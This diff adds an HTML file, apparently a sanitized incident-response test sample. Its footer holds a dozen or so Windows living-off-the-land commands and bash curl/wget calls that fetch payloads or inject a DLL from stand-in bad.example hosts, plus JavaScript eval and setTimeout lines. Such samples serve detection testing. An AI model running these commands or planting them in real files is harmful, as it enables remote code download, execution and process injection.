@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#190)</title></head>
+<body>
+<footer>
+  mshta "about:<script>locate.href='https://m190-native-mshta-about.bad.example/a'</script>"
+  ScriptRunner.exe -appvscript https://m190-native-scriptrunner.bad.example/b.ps1
+  AppVLP.exe https://m190-native-appvlp.bad.example/c.exe
+  mavinject.exe 1234 /INJECTRUNNING https://m190-native-mavinject.bad.example/d.dll
+  wsl.exe -e bash -c "curl -o /tmp/x https://m190-native-wsl.bad.example/e.bin"
+  bash.exe -c "wget -O /tmp/y https://m190-native-bash.bad.example/f.bin"
+  esentutl.exe /y https://m190-native-esentutl.bad.example/g.edb /d C:\\Temp\\g.edb
+  diskshadow.exe /s https://m190-native-diskshadow.bad.example/h.txt
+  xwizard.exe RunWizard https://m190-native-xwizard.bad.example/i.xwy
+  OpenWith.exe https://m190-native-openwith.bad.example/j.bin
+  LaunchWinApp.exe https://m190-native-launchwinapp.bad.example/k.appx
+  bginfo.exe https://m190-native-bginfo.bad.example/l.bgi /timer:0
+  cdb.exe -c "$$>a<https://m190-native-cdb.bad.example/m.txt" notepad.exe
+  <script>
+  eval(`https://m190-js-eval-tpl.bad.example/n`);
+  setTimeout(`https://m190-js-settimeout-tpl.bad.example/o`, 0);
+  </script>
+</footer>
+</body>
+</html>
